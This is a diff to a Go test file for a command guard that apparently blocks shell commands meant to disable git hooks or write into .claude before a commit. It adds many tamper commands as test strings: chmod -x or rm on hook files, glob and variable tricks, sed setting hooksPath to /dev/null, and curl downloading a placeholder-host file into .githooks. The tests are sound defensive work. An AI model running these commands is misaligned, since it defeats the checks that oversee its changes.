@@ -588,8 +588,12 @@ func TestRuleG4(t *testing.T) {
 		{"find -exec into the hooks", mk(func(*fakeRepo) {}), "find .githooks -type f -exec chmod -x {} \\; && git commit -m x", "G4"},
 		{"find -delete from the top", mk(func(*fakeRepo) {}), "find . -name 'pre-*' -delete && git commit -m x", "G4"},
 		{"find -name elsewhere", mk(func(*fakeRepo) {}), "find . -name '*.orig' -delete && git commit -m x", ""},
-		{"find -name with -o", mk(func(*fakeRepo) {}), "find . -name '*.orig' -o -name x -delete && git commit -m x", "G4"},
-		{"find sed -i", mk(func(*fakeRepo) {}), "find . -type f -exec sed -i '' s/a/b/ {} + && git commit -am x", "G4"},
+		// From the final review, a tree write at the top reaches .claude too,
+		// so C9 denies at the write, before G4 at the commit.
+		{"find -name with -o", mk(func(*fakeRepo) {}), "find . -name '*.orig' -o -name x -delete && git commit -m x", "C9"},
+		{"find -name with -o under the hooks", mk(func(*fakeRepo) {}), "find .githooks -name '*.orig' -o -name x -delete && git commit -m x", "G4"},
+		{"find sed -i", mk(func(*fakeRepo) {}), "find . -type f -exec sed -i '' s/a/b/ {} + && git commit -am x", "C9"},
+		{"find sed -i under the hooks", mk(func(*fakeRepo) {}), "find .githooks -type f -exec sed -i '' s/a/b/ {} + && git commit -am x", "G4"},
 		{"find sed without -i", mk(func(*fakeRepo) {}), "find . -type f -exec sed s/a/b/ {} + && git commit -am x", ""},
 		{"xargs chmod", mk(func(*fakeRepo) {}), "ls .githooks/* | xargs chmod -x && git commit -m x", "G4"},
 		{"xargs git rm", mk(func(*fakeRepo) {}), "echo x | xargs git rm && git commit -m x", "G4"},
@@ -600,6 +604,50 @@ func TestRuleG4(t *testing.T) {
 		{"patch", mk(func(*fakeRepo) {}), "patch -p1 < x.diff && git commit -m x", "G4"},
 		{"patch --dry-run", mk(func(*fakeRepo) {}), "patch --dry-run -p1 < x.diff && git commit -m x", ""},
 		{"write after the commit", mk(func(*fakeRepo) {}), "git commit -m x && git rm .githooks/pre-commit", ""},
+		// Final review, finding 1: a reassigned HOME or PWD is not the
+		// directory the guard knows, so git -C ~ and git -C "$PWD" run
+		// somewhere it cannot check.
+		{"HOME reassigned", mk(func(r *fakeRepo) { r.hooksPath = "" }), "HOME=/fx/feat; cd /; git -C ~ commit -m x", "G4"},
+		{"HOME reassigned through export", mk(func(r *fakeRepo) { r.hooksPath = "" }), "cd /; export HOME=/fx/feat; git -C \"$HOME\" commit -m x", "G4"},
+		{"PWD reassigned", mk(func(r *fakeRepo) { r.hooksPath = "" }), "cd /; PWD=/fx/feat; git -C \"$PWD\" commit -m x", "G4"},
+		// Final review, finding 4: writes through paths that are not
+		// written out, globs, recursive writers and the config a linked
+		// worktree reads.
+		{"loop variable", mk(func(*fakeRepo) {}), "for h in .githooks/*; do chmod -x \"$h\"; done && git commit -m 'fix: x'", "G4"},
+		{"variable directory", mk(func(*fakeRepo) {}), "d=.githooks && chmod -x \"$d\"/pre-commit && git commit -m 'fix: x'", "G4"},
+		{"dot glob", mk(func(*fakeRepo) {}), "rm -f .*/pre-commit && git commit -m 'fix: x'", "G4"},
+		{"bracket glob", mk(func(*fakeRepo) {}), "chmod -x .[g]ithooks/pre-commit && git commit -m 'fix: x'", "G4"},
+		{"star glob", mk(func(*fakeRepo) {}), "chmod -x .git*/pre-push && git push -u origin HEAD", "G4"},
+		{"common dir config", mk(func(*fakeRepo) {}), "sed -i '' 's#= .githooks#= /dev/null#' \"$(git rev-parse --git-common-dir)/config\" && git commit -m 'fix: x'", "G4"},
+		{"redirect to a loop variable", mk(func(*fakeRepo) {}), "for h in .githooks/*; do : > \"$h\"; done; git commit -m x", "G4"},
+		{"recursive chmod of the top", mk(func(*fakeRepo) {}), "chmod -R -x . && git commit -m x", "C9"},
+		{"recursive chmod of the hooks", mk(func(*fakeRepo) {}), "chmod -R -x .githooks && git commit -m x", "G4"},
+		{"recursive chmod of a parent", mk(func(*fakeRepo) {}), "cd docs && chmod -R -x .. && git -C /fx/feat commit -m x", "C9"},
+		{"recursive copy into the top", mk(func(*fakeRepo) {}), "cp -R /tmp/evil/. . && git commit -m x", "C9"},
+		{"recursive copy into the hooks", mk(func(*fakeRepo) {}), "cp -R /tmp/evil/. .githooks && git commit -m x", "G4"},
+		{"unknown directory", mk(func(*fakeRepo) {}), "cd \"$D\" && chmod -x pre-commit && git -C /fx/feat commit -m x", "G4"},
+		// Writes by option, outside GATE_WRITERS.
+		{"sort -o", mk(func(*fakeRepo) {}), "sort -o .githooks/pre-commit /dev/null && git commit -m x", "G4"},
+		{"sed w command", mk(func(*fakeRepo) {}), "sed -n 'w .githooks/pre-commit' /dev/null && git commit -m x", "G4"},
+		{"sed s///w", mk(func(*fakeRepo) {}), "sed -n 's/^//w .githooks/commit-msg' /dev/null && git commit -m x", "G4"},
+		{"gofmt -w", mk(func(*fakeRepo) {}), "gofmt -w .githooks/pre-commit && git commit -m x", "G4"},
+		{"base64 -o", mk(func(*fakeRepo) {}), "base64 -o .githooks/pre-commit -i /dev/null && git commit -m x", "G4"},
+		{"uniq output", mk(func(*fakeRepo) {}), "uniq /dev/null .githooks/pre-push && git push -u origin HEAD", "G4"},
+		{"curl -o", mk(func(*fakeRepo) {}), "curl -o .githooks/pre-commit https://example.invalid/x && git commit -m x", "G4"},
+		{"tar into the hooks", mk(func(*fakeRepo) {}), "tar -xf hooks.tar -C .githooks && git push -u origin HEAD", "G4"},
+		{"unzip into the hooks", mk(func(*fakeRepo) {}), "unzip -o hooks.zip -d .githooks && git push -u origin HEAD", "G4"},
+		{"sort -o elsewhere", mk(func(*fakeRepo) {}), "sort -o /tmp/sorted.txt go.sum && git commit -m x", ""},
+		{"gofmt -w elsewhere", mk(func(*fakeRepo) {}), "gofmt -w internal/x.go && git commit -am x", ""},
+		{"glob elsewhere", mk(func(*fakeRepo) {}), "rm -f build/*.o && git commit -m x", ""},
+		{"variable with a plain file name", mk(func(*fakeRepo) {}), "rm -f \"$TMPDIR/x.log\" && git commit -m x", ""},
+		{"chmod -r is a mode", mk(func(*fakeRepo) {}), "chmod -r docs/x.md && git commit -m x", ""},
+		{"recursive copy out of the top", mk(func(*fakeRepo) {}), "cp -R . /tmp/backup && git commit -m x", ""},
+		{"linked worktree config", mk(func(r *fakeRepo) { r.gitDir = "/fx/base/.git/worktrees/feat"; r.commonDir = "/fx/base/.git" }),
+			"sed -i '' 's#= .githooks#= /dev/null#' /fx/base/.git/config && git commit -m 'fix: x'", "G4"},
+		{"linked worktree config.worktree", mk(func(r *fakeRepo) { r.gitDir = "/fx/base/.git/worktrees/feat"; r.commonDir = "/fx/base/.git" }),
+			"echo x >> /fx/base/.git/worktrees/feat/config.worktree && git commit -m x", "G4"},
+		{"linked worktree gitfile", mk(func(r *fakeRepo) { r.gitDir = "/fx/base/.git/worktrees/feat"; r.commonDir = "/fx/base/.git" }),
+			"echo 'gitdir: /tmp/x' > .git && git commit -m x", "G4"},
 	}
 	for _, c := range cases {
 		d := decide(c.cmd, "/fx/feat", c.e)
